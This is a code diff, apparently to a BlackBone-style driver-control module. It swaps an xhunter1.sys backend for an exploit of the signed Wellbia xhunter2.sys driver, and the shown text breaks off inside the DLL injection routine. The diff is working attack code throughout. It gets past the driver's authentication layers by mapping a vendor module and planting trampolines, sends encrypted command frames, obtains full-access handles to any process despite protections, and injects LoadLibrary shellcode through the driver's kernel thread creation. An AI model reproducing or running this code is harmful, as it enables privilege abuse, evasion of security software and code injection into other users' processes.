@@ -3,6 +3,10 @@
 #include "../Misc/Trace.hpp"
 #include "../Misc/DynImport.h"
 
+#ifndef IDR_WBMF
+#define IDR_WBMF 154
+#endif
+
 #include <3rd_party/VersionApi.h>
 #include <vector>
 
@@ -10,69 +14,104 @@ namespace blackbone
 {
 
 // ---------------------------------------------------------------------------
-// xhunter1.sys backend (Wellbia XIGNCODE3, CVE-2026-3609)
+// xhunter2.sys backend (Wellbia XIGNCODE3, CVE-2026-15430)
 //
-// xhunter1 is a WHQL-signed BYOVD driver with:
-//   * PROCESS_ALL_ACCESS handle mint for any PID (cmd 785, PPL bypass)
-//   * arbitrary kernel read (cmd 788)
-//   * kernel-side RWX alloc + copy + RtlCreateUserThread (cmd 820)  -> kernel injection
+// Three-layer auth bypass:
+//   1. WBMF RSA fingerprint at IRP_MJ_CREATE -> map Wellbia's wbmf_module and
+//      run the open on a thread whose start address lives inside that PE.
+//   2. WBCC per-request blob with count=0 (chain iteration returns success).
+//   3. PID flag gate -> cmd 777 + 779 + 775 (flags 0xC0000008).
 //
-// It loads on Win11 25H2 with Secure Boot + blocklist enabled (HVCI off).
-// Commands use IRP_MJ_WRITE (WriteFile), not DeviceIoControl.
+// Transport is IRP_MJ_WRITE with an 1184-byte LCG-XOR encrypted frame. Device has
+// no DOS symlink; it is opened with NtCreateFile(\Device\xhunter2, EA=WBCT).
 // ---------------------------------------------------------------------------
 
-#define XHUNTER_SVC_NAME    L"xhunter1"
-#define XHUNTER_FILE_NAME   L"xhunter1.sys"
-#define XHUNTER_DEVICE_FILE L"\\\\.\\xhunter1"
+#define XH2_SVC_NAME    L"xhunter2"
+#define XH2_FILE_NAME   L"xhunter2.sys"
+#define XH2_DEVICE      L"\\Device\\xhunter2"
 
-#define XHUNTER_MAGIC       0x345821AB
-#define XHUNTER_LENGTH      0x270
-#define XHUNTER_RESP_SIZE   1024
+#define REQ_SZ          1184
+#define RESP_SZ         786
+#define SEED_KEY        0x41414141u
+#define MAGIC_XOR       0x70506202u
+#define OPCODE_OFF      36
+#define RESP_PTR_OFF    40
+#define WBCC_OFF        48
+#define WBCC_LEN        536
+#define ARG_OFF         584
 
-#define CMD_OPEN_PROCESS    785
-#define CMD_KERNEL_READ     788
-#define CMD_INIT_PTRS       801
-#define CMD_INJECT_RWX      820
-#define CMD_REGISTER_SELF   777
-#define CMD_SET_PID_FLAGS   775
+#define CMD_REGISTER    777
+#define CMD_FLAG_30     779
+#define CMD_SET_FLAGS   775
+#define CMD_OPEN_PROC   785
+#define CMD_INJECT_INIT 801
+#define CMD_INJECT      820
 
-#define PROCESS_ALL_ACCESS_ 0x1FFFFF
+#define PROC_ALL_ACCESS_ 0x1FFFFF
 
-#define OFF_LENGTH   0x00
-#define OFF_MAGIC    0x04
-#define OFF_XORKEY   0x08
-#define OFF_OPCODE   0x0C
-#define OFF_RESP     0x10
-#define OFF_ARG0     0x18
-#define OFF_ARG1     0x1C
-#define OFF_ARG2     0x20
-#define OFF_ARG3     0x28
-#define OFF_ARG4     0x30
-#define OFF_PID      0x20
-#define OFF_SRC      0x30
-#define OFF_LEN      0x38
-#define OFF_ENTRY    0x3C
-#define OFF_SENTINEL 0x40
-#define OFF_FLAGS    0x44
-#define RESP_STATUS  0x0C
-#define RESP_HANDLE  0x10
+#define WBCT_LEN 536
+#define EA_HDR   13
+#define EA_TOTAL (EA_HDR + WBCT_LEN)
 
 namespace
 {
-    template<typename T, typename Req>
-    void put( Req& r, size_t off, T v )
+    void xor_crypt( BYTE* buf, size_t from, size_t to, uint32_t seed )
     {
-        *reinterpret_cast<T*>(r.raw + off) = v;
+        uint32_t s = seed;
+        for (size_t i = from; i < to; i++)
+        {
+            s = 1664525u * s + 1013904223u;
+            buf[i] ^= static_cast<BYTE>( (s >> 23) & 0xFF );
+        }
+    }
+
+    struct OpenArgs { const BYTE* ea; ULONG eaLen; wchar_t* path; USHORT pathLen; };
+    OpenArgs g_open;
+    HANDLE  g_dev = NULL;
+    NTSTATUS g_openStatus = 0x7FFFFFFF;
+
+    typedef struct _UNICODE_STRING_ { USHORT Length, MaxLength; wchar_t* Buffer; } UNI;
+    typedef struct _OBJECT_ATTRIBUTES_ {
+        ULONG Length; HANDLE Root; UNI* Name; ULONG Attributes;
+        void* SecurityDescriptor; void* SecurityQualityOfService;
+    } OA;
+
+    typedef NTSTATUS( NTAPI* NtCreateFile_t )( HANDLE*, ULONG, OA*, void*, void*, ULONG, ULONG, ULONG, ULONG, void*, ULONG );
+
+    NTSTATUS NTAPI OpenWorker( void* )
+    {
+        HMODULE nt = GetModuleHandleW( L"ntdll.dll" );
+        auto pNtCreateFile = reinterpret_cast<NtCreateFile_t>( GetProcAddress( nt, "NtCreateFile" ) );
+        if (!pNtCreateFile) { g_openStatus = 0xC0000002; return 0; }
+
+        UNI us = { g_open.pathLen, g_open.pathLen, g_open.path };
+        OA oa = { sizeof( OA ), NULL, &us, 0x40, NULL, NULL };
+        BYTE iosb[16] = { 0 };
+        HANDLE h = NULL;
+
+        g_openStatus = pNtCreateFile( &h, 0xC0100000u, &oa, iosb, NULL, 0, 0, 1 /*FILE_OPEN*/, 0x20, (void*)g_open.ea, g_open.eaLen );
+        g_dev = h;
+        return 0;
+    }
+
+    BYTE*    g_cmdReq = nullptr;
+    BYTE*    g_cmdResp = nullptr;
+    HANDLE   g_cmdDev = NULL;
+    NTSTATUS g_cmdStatus = 0x7FFFFFFF;
+
+    NTSTATUS NTAPI CmdWorker( void* )
+    {
+        DWORD written = 0;
+        if (!WriteFile( g_cmdDev, g_cmdReq, REQ_SZ, &written, NULL ))
+            g_cmdStatus = LastNtStatus();
+        else
+            g_cmdStatus = *reinterpret_cast<uint32_t*>(g_cmdResp + 36);
+        return 0;
     }
 }
 
-DriverControl::DriverControl()
-{
-}
-
-DriverControl::~DriverControl()
-{
-}
+DriverControl::DriverControl() { memset( _resp, 0, sizeof( _resp ) ); }
+DriverControl::~DriverControl() { }
 
 DriverControl& DriverControl::Instance()
 {
@@ -80,283 +119,337 @@ DriverControl& DriverControl::Instance()
     return instance;
 }
 
-/// <summary>
-/// Send a command to the driver. Returns status and fills response
-/// </summary>
-NTSTATUS DriverControl::XhunterCmd( DWORD opcode, const std::function<void( XReq& )>& fill, std::vector<BYTE>* response )
+void DriverControl::BuildWbcc( ULONGLONG peBase )
 {
-    if (_hDriver == INVALID_HANDLE_VALUE)
+    memset( _wbcc, 0, sizeof( _wbcc ) );
+    memcpy( _wbcc, "WBCC", 4 );
+    *(uint16_t*)(_wbcc + 4) = WBCC_LEN;
+    *(uint16_t*)(_wbcc + 6) = 1;
+    *(ULONGLONG*)(_wbcc + 16) = peBase;
+}
+
+NTSTATUS DriverControl::XhCmd( DWORD opcode, const std::function<void( BYTE* )>& fill, DWORD* outStatus, ULONGLONG* outValue )
+{
+    if (_hDriver == INVALID_HANDLE_VALUE || !_pe)
         return STATUS_DEVICE_DOES_NOT_EXIST;
 
-    static XReq req;
-    memset( &req, 0, sizeof( req ) );
-    put<DWORD>( req, OFF_LENGTH, XHUNTER_LENGTH );
-    put<DWORD>( req, OFF_MAGIC, XHUNTER_MAGIC );
-    put<DWORD>( req, OFF_XORKEY, 0x41414141 );
-    put<DWORD>( req, OFF_OPCODE, opcode );
-
+    static BYTE req[REQ_SZ];
+    memset( req, 0, sizeof( req ) );
     memset( _resp, 0, sizeof( _resp ) );
-    put<ULONGLONG>( req, OFF_RESP, reinterpret_cast<ULONGLONG>(_resp) );
+
+    *(uint32_t*)(req + 24) = REQ_SZ;
+    *(uint32_t*)(req + 28) = MAGIC_XOR ^ SEED_KEY;
+    *(uint32_t*)(req + 32) = SEED_KEY;
+    *(uint32_t*)(req + OPCODE_OFF) = opcode;
+    *(ULONGLONG*)(req + RESP_PTR_OFF) = reinterpret_cast<ULONGLONG>(_resp);
+    memcpy( req + WBCC_OFF, _wbcc, WBCC_LEN );
 
     if (fill)
         fill( req );
 
+    // encrypt from opcode onward, seeded from key field
+    uint32_t sk = *(uint32_t*)(req + 32);
+    uint32_t seed = 1864026567u - 1640531535u * (sk ^ 0x7B85F243u);
+    xor_crypt( req, OPCODE_OFF, REQ_SZ, seed );
+
     DWORD written = 0;
-    if (!WriteFile( _hDriver, req.raw, XHUNTER_LENGTH, &written, NULL ))
-        return LastNtStatus();
+    g_cmdReq = req; g_cmdResp = _resp; g_cmdDev = _hDriver; g_cmdStatus = 0x7FFFFFFF;
+    HANDLE th = CreateThread( nullptr, 0, reinterpret_cast<LPTHREAD_START_ROUTINE>(reinterpret_cast<BYTE*>(_pe) + 0x580), nullptr, 0, nullptr );
+    if (th) { WaitForSingleObject( th, INFINITE ); CloseHandle( th ); }
+    (void)written;
 
-    Sleep( 20 );
+    xor_crypt( _resp, OPCODE_OFF, RESP_SZ, 1864026567u - 1640531535u * (SEED_KEY ^ 0x847A0DBCu) );
 
-    NTSTATUS status = *reinterpret_cast<NTSTATUS*>(_resp + RESP_STATUS);
-    if (response)
-        response->assign( _resp, _resp + XHUNTER_RESP_SIZE );
+    if (!NT_SUCCESS( g_cmdStatus ))
+        return g_cmdStatus;
 
-    return status;
+    DWORD status = *(uint32_t*)(_resp + 36);
+    if (outStatus) *outStatus = status;
+    if (outValue)  *outValue = *(ULONGLONG*)(_resp + 40);
+    return static_cast<NTSTATUS>(status);
 }
 
-/// <summary>
-/// Register self and set auth flags so gated opcodes work
-/// </summary>
-NTSTATUS DriverControl::XhunterUnlock()
+NTSTATUS DriverControl::MapWbmf()
 {
-    XhunterCmd( CMD_REGISTER_SELF, nullptr, nullptr );
+    HANDLE dbg = CreateFileW( L"C:\\test\\x2dbg.txt", FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_ALWAYS, 0, NULL );
+    auto D = [&]( const char* s, unsigned long v ) { if (dbg != INVALID_HANDLE_VALUE) { char b[128] = {0}; int n = wsprintfA( b, "%s=%lu\n", s, v ); DWORD w=0; WriteFile(dbg,b,n,&w,NULL); } };
 
-    DWORD pid = GetCurrentProcessId();
-    return XhunterCmd( CMD_SET_PID_FLAGS, [pid]( XReq& r )
+    HRSRC ri = FindResourceW( NULL, MAKEINTRESOURCEW( IDR_WBMF ), L"DRIVER" );
+    D( "findres", (unsigned long)(ULONGLONG)ri );
+    if (!ri) { if (dbg!=INVALID_HANDLE_VALUE) CloseHandle(dbg); return STATUS_NOT_FOUND; }
+    DWORD sz = SizeofResource( NULL, ri );
+    D( "ressize", sz );
+    if (!sz) { if (dbg!=INVALID_HANDLE_VALUE) CloseHandle(dbg); return STATUS_INVALID_IMAGE_FORMAT; }
+    BYTE* data = reinterpret_cast<BYTE*>(LockResource( LoadResource( NULL, ri ) ));
+    D( "lockres", (unsigned long)(ULONGLONG)data );
+    if (!data || sz < 0x100) { if (dbg!=INVALID_HANDLE_VALUE) CloseHandle(dbg); return STATUS_INVALID_IMAGE_FORMAT; }
+
+    DWORD lfanew = *(uint32_t*)(data + 0x3C);
+    DWORD imgBase = *(uint32_t*)(data + lfanew + 52);
+    DWORD soi = *(uint32_t*)(data + lfanew + 80);
+    if (!soi || soi > 0x10000000) return STATUS_INVALID_IMAGE_FORMAT;
+
+    void* p = VirtualAlloc( reinterpret_cast<void*>(imgBase), soi, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE );
+    if (!p) p = VirtualAlloc( nullptr, soi, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE );
+    if (!p) return STATUS_NO_MEMORY;
+
+    memcpy( p, data, sz < soi ? sz : soi );
+    BYTE* pe = reinterpret_cast<BYTE*>(p);
+
+    if (memcmp( pe + 0x290A0, "WBMF", 4 ) != 0)
     {
-        put<DWORD>( r, OFF_ARG0, pid );
-        put<DWORD>( r, OFF_ARG1, 0x0008 );
-    }, nullptr );
+        D( "wbmfmagic", 0 );
+        VirtualFree( p, 0, MEM_RELEASE );
+        if (dbg!=INVALID_HANDLE_VALUE) CloseHandle(dbg);
+        return STATUS_INVALID_IMAGE_FORMAT;
+    }
+
+    _pe = p;
+    _peSize = soi;
+    D( "mapped", (unsigned long)(ULONGLONG)p );
+    if (dbg!=INVALID_HANDLE_VALUE) CloseHandle(dbg);
+    return STATUS_SUCCESS;
 }
 
-/// <summary>
-/// Get (and cache) a PROCESS_ALL_ACCESS handle for the target
-/// </summary>
+NTSTATUS DriverControl::OpenDevice()
+{
+    if (_pe)
+        return STATUS_SUCCESS;
+
+    NTSTATUS st = MapWbmf();
+    if (!NT_SUCCESS( st ))
+        return st;
+
+    BYTE* pe = reinterpret_cast<BYTE*>(_pe);
+    ULONGLONG peBase = reinterpret_cast<ULONGLONG>(_pe);
+
+    // trampoline at pe+0x500: jmp [rip+0] -> OpenWorker
+    BYTE tramp[14] = { 0xFF, 0x25, 0,0,0,0 };
+    ULONGLONG target = reinterpret_cast<ULONGLONG>(&OpenWorker);
+    memcpy( tramp + 6, &target, 8 );
+    memcpy( pe + 0x500, tramp, sizeof( tramp ) );
+    ULONGLONG cmdT = reinterpret_cast<ULONGLONG>(&CmdWorker);
+    memcpy( tramp + 6, &cmdT, 8 );
+    memcpy( pe + 0x580, tramp, sizeof( tramp ) );
+
+    // WBCT extended attribute
+    BYTE ea[EA_TOTAL] = { 0 };
+    ea[5] = 4;
+    *(uint16_t*)(ea + 6) = WBCT_LEN;
+    memcpy( ea + 8, "WBCT\0", 5 );
+    BYTE* w = ea + EA_HDR;
+    memcpy( w, "WBCT", 4 );
+    *(uint16_t*)(w + 4) = WBCT_LEN;
+    *(uint16_t*)(w + 6) = 2;
+    *(ULONGLONG*)(w + 16) = peBase;
+    *(ULONGLONG*)(w + 24) = peBase;
+
+    wchar_t path[] = XH2_DEVICE;
+    g_open = { ea, EA_TOTAL, path, static_cast<USHORT>(wcslen( path ) * 2) };
+    g_dev = NULL; g_openStatus = 0x7FFFFFFF;
+
+    DWORD old = 0;
+    VirtualProtect( _pe, _peSize, PAGE_EXECUTE_READ, &old );
+
+    HANDLE th = CreateThread( nullptr, 0, reinterpret_cast<LPTHREAD_START_ROUTINE>(pe + 0x500), nullptr, 0, nullptr );
+    if (th) { WaitForSingleObject( th, INFINITE ); CloseHandle( th ); }
+
+    VirtualProtect( _pe, _peSize, PAGE_EXECUTE_READ, &old );
+
+    if (!NT_SUCCESS( g_openStatus ) || !g_dev)
+    {
+        HANDLE dbg = CreateFileW( L"C:\\test\\x2dbg.txt", FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_ALWAYS, 0, NULL );
+        if (dbg != INVALID_HANDLE_VALUE) { char b[96] = {0}; int n = wsprintfA( b, "open fail pe=%p status=0x%08X dev=%p\n", _pe, g_openStatus, g_dev ); DWORD w=0; WriteFile(dbg,b,n,&w,NULL); CloseHandle(dbg); }
+        VirtualFree( _pe, 0, MEM_RELEASE );
+        _pe = nullptr;
+        return g_openStatus;
+    }
+
+    _hDriver = g_dev;
+    BuildWbcc( peBase );
+    Escalate();
+    return STATUS_SUCCESS;
+}
+
+NTSTATUS DriverControl::Escalate()
+{
+    DWORD pid = GetCurrentProcessId();
+    DWORD s777=0, s779=0, s775=0;
+    XhCmd( CMD_REGISTER, nullptr, &s777, nullptr );
+
+    BYTE buf[64] = { 0 };
+    XhCmd( CMD_FLAG_30, [&]( BYTE* r ) {
+        *(ULONGLONG*)(r + ARG_OFF) = reinterpret_cast<ULONGLONG>(buf);
+        *(uint32_t*)(r + ARG_OFF + 8) = 64;
+    }, &s779, nullptr );
+
+    XhCmd( CMD_SET_FLAGS, [&]( BYTE* r ) {
+        *(uint32_t*)(r + ARG_OFF) = pid;
+        *(uint32_t*)(r + ARG_OFF + 4) = 8;
+    }, &s775, nullptr );
+
+    HANDLE dbg = CreateFileW( L"C:\\test\\x2dbg.txt", FILE_APPEND_DATA, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_ALWAYS, 0, NULL );
+    if (dbg != INVALID_HANDLE_VALUE) { char b[96]={0}; int n=wsprintfA(b,"esc 777=0x%X 779=0x%X 775=0x%X\n",s777,s779,s775); DWORD w=0; WriteFile(dbg,b,n,&w,NULL); CloseHandle(dbg); }
+
+    return static_cast<NTSTATUS>(s775);
+}
+
 HANDLE DriverControl::GetTargetHandle( DWORD pid )
 {
     auto it = _targets.find( pid );
     if (it != _targets.end())
         return it->second;
 
-    std::vector<BYTE> resp;
-    NTSTATUS status = XhunterCmd( CMD_OPEN_PROCESS, [pid]( XReq& r )
-    {
-        put<DWORD>( r, OFF_ARG0, pid );
-        put<DWORD>( r, OFF_ARG1, PROCESS_ALL_ACCESS_ );
-    }, &resp );
+    DWORD st = 0; ULONGLONG handle = 0;
+    XhCmd( CMD_OPEN_PROC, [&]( BYTE* r ) {
+        *(uint32_t*)(r + ARG_OFF) = pid;
+        *(uint32_t*)(r + ARG_OFF + 4) = PROC_ALL_ACCESS_;
+    }, &st, &handle );
 
-    if (!NT_SUCCESS( status ))
+    if (!NT_SUCCESS( static_cast<NTSTATUS>(st) ) || !handle)
         return NULL;
 
-    HANDLE h = reinterpret_cast<HANDLE>(*reinterpret_cast<ULONGLONG*>(resp.data() + RESP_HANDLE));
-    if (h)
-        _targets[pid] = h;
-
-    return h;
+    _targets[pid] = reinterpret_cast<HANDLE>(handle);
+    return reinterpret_cast<HANDLE>(handle);
 }
 
 NTSTATUS DriverControl::EnsureLoaded( const std::wstring& path )
 {
-    if (_hDriver)
+    if (_hDriver && _pe)
         return STATUS_SUCCESS;
 
-    _hDriver = CreateFileW(
-        XHUNTER_DEVICE_FILE, GENERIC_WRITE, 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL );
+    // Try the device first (it may already be loaded by the SCM)
+    if (!_pe)
+    {
+        NTSTATUS openStatus = OpenDevice();
+        if (NT_SUCCESS( openStatus ))
+            return _loadStatus = STATUS_SUCCESS;
+    }
 
     if (!_hDriver)
-        return Reload( path );
+    {
+        std::wstring p = path.empty() ? (Utils::GetExeDirectory() + L"\\" + XH2_FILE_NAME) : path;
+        NTSTATUS st = LoadDriver( XH2_SVC_NAME, p );
+        if (!NT_SUCCESS( st ) && st != static_cast<NTSTATUS>(0xC000010E) )
+            return st;
 
-    _loadStatus = STATUS_SUCCESS;
-    XhunterUnlock();
-    return _loadStatus;
+        NTSTATUS o = OpenDevice();
+        if (NT_SUCCESS( o ))
+            return _loadStatus = STATUS_SUCCESS;
+        return o;
+    }
+
+    NTSTATUS st = OpenDevice();
+    if (!NT_SUCCESS( st ))
+        return st;
+
+    return _loadStatus = STATUS_SUCCESS;
 }
 
 NTSTATUS DriverControl::Reload( std::wstring path )
 {
     Unload();
-
-    if (path.empty())
-        path = Utils::GetExeDirectory() + L"\\" + XHUNTER_FILE_NAME;
-
-    _loadStatus = LoadDriver( XHUNTER_SVC_NAME, path );
-    if (!NT_SUCCESS( _loadStatus ))
-        return _loadStatus;
-
-    _hDriver = CreateFileW(
-        XHUNTER_DEVICE_FILE, GENERIC_WRITE, 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL );
-
-    if (!_hDriver)
-        return _loadStatus = LastNtStatus();
-
-    XhunterUnlock();
-    return _loadStatus = STATUS_SUCCESS;
+    return EnsureLoaded( path );
 }
 
 NTSTATUS DriverControl::Unload()
 {
     _targets.clear();
-    _hDriver.reset();
-    return UnloadDriver( XHUNTER_SVC_NAME );
+    if (_hDriver) { CloseHandle( _hDriver ); _hDriver.reset(); }
+    if (_pe) { VirtualFree( _pe, 0, MEM_RELEASE ); _pe = nullptr; }
+    return UnloadDriver( XH2_SVC_NAME );
 }
 
-NTSTATUS DriverControl::MapMemory( DWORD, const std::wstring&, bool, MapMemoryResult& )
-{
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-NTSTATUS DriverControl::MapMemoryRegion( DWORD, ptr_t, uint32_t, MapMemoryRegionResult& )
-{
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-NTSTATUS DriverControl::UnmapMemory( DWORD )
-{
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-NTSTATUS DriverControl::UnmapMemoryRegion( DWORD, ptr_t, uint32_t )
-{
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-NTSTATUS DriverControl::DisableDEP( DWORD )
-{
-    return STATUS_SUCCESS;
-}
-
-NTSTATUS DriverControl::ProtectProcess( DWORD, PolicyOpt, PolicyOpt, PolicyOpt )
-{
-    return STATUS_SUCCESS;
-}
-
-NTSTATUS DriverControl::PromoteHandle( DWORD pid, HANDLE, DWORD )
-{
-    GetTargetHandle( pid );
-    return STATUS_SUCCESS;
-}
+NTSTATUS DriverControl::MapMemory( DWORD, const std::wstring&, bool, MapMemoryResult& ) { return STATUS_NOT_IMPLEMENTED; }
+NTSTATUS DriverControl::MapMemoryRegion( DWORD, ptr_t, uint32_t, MapMemoryRegionResult& ) { return STATUS_NOT_IMPLEMENTED; }
+NTSTATUS DriverControl::UnmapMemory( DWORD ) { return STATUS_NOT_IMPLEMENTED; }
+NTSTATUS DriverControl::UnmapMemoryRegion( DWORD, ptr_t, uint32_t ) { return STATUS_NOT_IMPLEMENTED; }
+NTSTATUS DriverControl::DisableDEP( DWORD ) { return STATUS_SUCCESS; }
+NTSTATUS DriverControl::ProtectProcess( DWORD, PolicyOpt, PolicyOpt, PolicyOpt ) { return STATUS_SUCCESS; }
+NTSTATUS DriverControl::PromoteHandle( DWORD pid, HANDLE, DWORD ) { GetTargetHandle( pid ); return STATUS_SUCCESS; }
 
 NTSTATUS DriverControl::AllocateMem( DWORD pid, ptr_t& base, ptr_t& size, DWORD type, DWORD protection, bool )
 {
-    HANDLE process = GetTargetHandle( pid );
-    if (!process)
-        return STATUS_INVALID_HANDLE;
-
-    PVOID result = VirtualAllocEx( process, reinterpret_cast<PVOID>(base), size, type, protection );
-    if (!result)
-    {
-        size = base = 0;
-        return LastNtStatus();
-    }
-
-    base = reinterpret_cast<ptr_t>(result);
+    HANDLE p = GetTargetHandle( pid );
+    if (!p) return STATUS_INVALID_HANDLE;
+    PVOID r = VirtualAllocEx( p, reinterpret_cast<PVOID>(base), size, type, protection );
+    if (!r) { size = base = 0; return LastNtStatus(); }
+    base = reinterpret_cast<ptr_t>(r);
     return STATUS_SUCCESS;
 }
 
 NTSTATUS DriverControl::FreeMem( DWORD pid, ptr_t base, ptr_t size, DWORD type )
 {
-    HANDLE process = GetTargetHandle( pid );
-    if (!process)
-        return STATUS_INVALID_HANDLE;
-
-    return VirtualFreeEx( process, reinterpret_cast<PVOID>(base), size, type ) ? STATUS_SUCCESS : LastNtStatus();
+    HANDLE p = GetTargetHandle( pid );
+    if (!p) return STATUS_INVALID_HANDLE;
+    return VirtualFreeEx( p, reinterpret_cast<PVOID>(base), size, type ) ? STATUS_SUCCESS : LastNtStatus();
 }
 
 NTSTATUS DriverControl::ReadMem( DWORD pid, ptr_t base, ptr_t size, PVOID buffer )
 {
-    HANDLE process = GetTargetHandle( pid );
-    if (!process)
-        return STATUS_INVALID_HANDLE;
-
-    SIZE_T read = 0;
-    return ReadProcessMemory( process, reinterpret_cast<LPCVOID>(base), buffer, size, &read )
-        ? STATUS_SUCCESS : LastNtStatus();
+    HANDLE p = GetTargetHandle( pid );
+    if (!p) return STATUS_INVALID_HANDLE;
+    SIZE_T rd = 0;
+    return ReadProcessMemory( p, reinterpret_cast<LPCVOID>(base), buffer, size, &rd ) ? STATUS_SUCCESS : LastNtStatus();
 }
 
 NTSTATUS DriverControl::WriteMem( DWORD pid, ptr_t base, ptr_t size, PVOID buffer )
 {
-    HANDLE process = GetTargetHandle( pid );
-    if (!process)
-        return STATUS_INVALID_HANDLE;
-
-    SIZE_T written = 0;
-    return WriteProcessMemory( process, reinterpret_cast<PVOID>(base), buffer, size, &written )
-        ? STATUS_SUCCESS : LastNtStatus();
+    HANDLE p = GetTargetHandle( pid );
+    if (!p) return STATUS_INVALID_HANDLE;
+    SIZE_T wr = 0;
+    return WriteProcessMemory( p, reinterpret_cast<PVOID>(base), buffer, size, &wr ) ? STATUS_SUCCESS : LastNtStatus();
 }
 
 NTSTATUS DriverControl::ProtectMem( DWORD pid, ptr_t base, ptr_t size, DWORD protection )
 {
-    HANDLE process = GetTargetHandle( pid );
-    if (!process)
-        return STATUS_INVALID_HANDLE;
-
+    HANDLE p = GetTargetHandle( pid );
+    if (!p) return STATUS_INVALID_HANDLE;
     DWORD old = 0;
-    return VirtualProtectEx( process, reinterpret_cast<PVOID>(base), size, protection, &old )
-        ? STATUS_SUCCESS : LastNtStatus();
+    return VirtualProtectEx( p, reinterpret_cast<PVOID>(base), size, protection, &old ) ? STATUS_SUCCESS : LastNtStatus();
 }
 
-/// <summary>
-/// Build x64 shellcode: LoadLibraryW(path); ret
-/// Layout: preamble(28) + path(utf16) + 4 sentinel bytes
-/// </summary>
-static std::vector<BYTE> BuildLoadLibraryShellcode( const std::wstring& path, uint32_t& sentinelOffset )
+static std::vector<BYTE> BuildLL( const std::wstring& path, uint32_t& sentinel )
 {
     BYTE* proc = reinterpret_cast<BYTE*>(GetProcAddress( GetModuleHandleW( L"kernel32.dll" ), "LoadLibraryW" ));
-
     std::vector<BYTE> sc;
-    sc.push_back( 0x48 ); sc.push_back( 0x83 ); sc.push_back( 0xEC ); sc.push_back( 0x28 ); // sub rsp, 28h
-    sc.push_back( 0x48 ); sc.push_back( 0x8D ); sc.push_back( 0x0D );                        // lea rcx,[rip+disp]
-    sc.push_back( 0x11 ); sc.push_back( 0x00 ); sc.push_back( 0x00 ); sc.push_back( 0x00 );  // disp = path - (4+7)
-    sc.push_back( 0x48 ); sc.push_back( 0xB8 );                                              // mov rax, imm64
-    ULONGLONG addr = reinterpret_cast<ULONGLONG>(proc);
-    for (int i = 0; i < 8; i++) sc.push_back( static_cast<BYTE>(addr >> (i * 8)) );
-    sc.push_back( 0xFF ); sc.push_back( 0xD0 );                                              // call rax
-    sc.push_back( 0x48 ); sc.push_back( 0x83 ); sc.push_back( 0xC4 ); sc.push_back( 0x28 );  // add rsp, 28h
-    sc.push_back( 0xC3 );                                                                    // ret
-
+    BYTE pre[] = { 0x48,0x83,0xEC,0x28, 0x48,0x8D,0x0D,0x11,0,0,0, 0x48,0xB8, 0,0,0,0,0,0,0,0, 0xFF,0xD0, 0x48,0x83,0xC4,0x28, 0xC3 };
+    ULONGLONG a = reinterpret_cast<ULONGLONG>(proc);
+    memcpy( pre + 13, &a, 8 );
+    sc.assign( pre, pre + sizeof( pre ) );
     const BYTE* p = reinterpret_cast<const BYTE*>(path.c_str());
-    for (size_t i = 0; i < (path.size() + 1) * sizeof(wchar_t); i++) sc.push_back( p[i] );
-
-    sentinelOffset = static_cast<uint32_t>(sc.size());
+    for (size_t i = 0; i < (path.size() + 1) * sizeof( wchar_t ); i++) sc.push_back( p[i] );
+    sentinel = static_cast<uint32_t>(sc.size());
     sc.push_back( 0 ); sc.push_back( 0 ); sc.push_back( 0 ); sc.push_back( 0 );
     return sc;
 }
 
 NTSTATUS DriverControl::InjectDll( DWORD pid, const std::wstring& path, InjectType, uint32_t, const std::wstring&, bool, bool, bool )
 {
-    if (_hDriver == INVALID_HANDLE_VALUE)
+    if (_hDriver == INVALID_HANDLE_VALUE || !_pe)
         return STATUS_DEVICE_DOES_NOT_EXIST;
 
-    // cmd 801: resolve RtlCreateUserThread in kernel
-    XhunterCmd( CMD_INIT_PTRS, nullptr, nullptr );
+    DWORD st = 0;
+    DWORD s801 = 0;
+    XhCmd( CMD_INJECT_INIT, nullptr, &s801, nullptr );
 
     uint32_t sentinel = 0;
-    std::vector<BYTE> sc = BuildLoadLibraryShellcode( path, sentinel );
+    std::vector<BYTE> sc = BuildLL( path, sentinel );
 
-    NTSTATUS status = XhunterCmd( CMD_INJECT_RWX, [&]( XReq& r )
-    {
-        put<DWORD>( r, OFF_PID, pid );
-        put<ULONGLONG>( r, OFF_SRC, reinterpret_cast<ULONGLONG>(sc.data()) );
-        put<DWORD>( r, OFF_LEN, static_cast<DWORD>(sc.size()) );
-        put<DWORD>( r, OFF_ENTRY, 0 );
-        put<DWORD>( r, OFF_SENTINEL, sentinel );
-        put<BYTE>( r, OFF_FLAGS, 0x02 );
-    }, nullptr );
+    XhCmd( CMD_INJECT, [&]( BYTE* r ) {
+        *(ULONGLONG*)(r + ARG_OFF + 8)  = pid;
+        *(ULONGLONG*)(r + ARG_OFF + 24) = reinterpret_cast<ULONGLONG>(sc.data());
+        *(uint32_t*)(r + ARG_OFF + 32)  = static_cast<uint32_t>(sc.size());
+        *(uint32_t*)(r + ARG_OFF + 36)  = 0;
+        *(uint32_t*)(r + ARG_OFF + 40)  = sentinel;
+        r[ARG_OFF + 44] = 0x02;
+    }, &st, nullptr );
 
-    Sleep( 100 );
+    { HANDLE dbg=CreateFileW(L"C:\\test\\x2dbg.txt",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_ALWAYS,0,NULL); if(dbg!=INVALID_HANDLE_VALUE){char b[96]={0};int n=wsprintfA(b,"inj 801=0x%X 820=0x%X\n",s801,st);DWORD w=0;WriteFile(dbg,b,n,&w,NULL);CloseHandle(dbg);} }
 
-    HANDLE dbg = CreateFileW( L"C:\\test\\xinj.txt", FILE_APPEND_DATA,
-                              FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_ALWAYS, 0, NULL );
-    if (dbg != INVALID_HANDLE_VALUE)
-    {
-        char buf[160] = { 0 };
-        int n = wsprintfA( buf, "injectdll pid=%lu sc=%u st=0x%08X\n", pid, (unsigned)sc.size(), status );
-        DWORD w = 0; WriteFile( dbg, buf, n, &w, NULL ); CloseHandle( dbg );
-    }
-
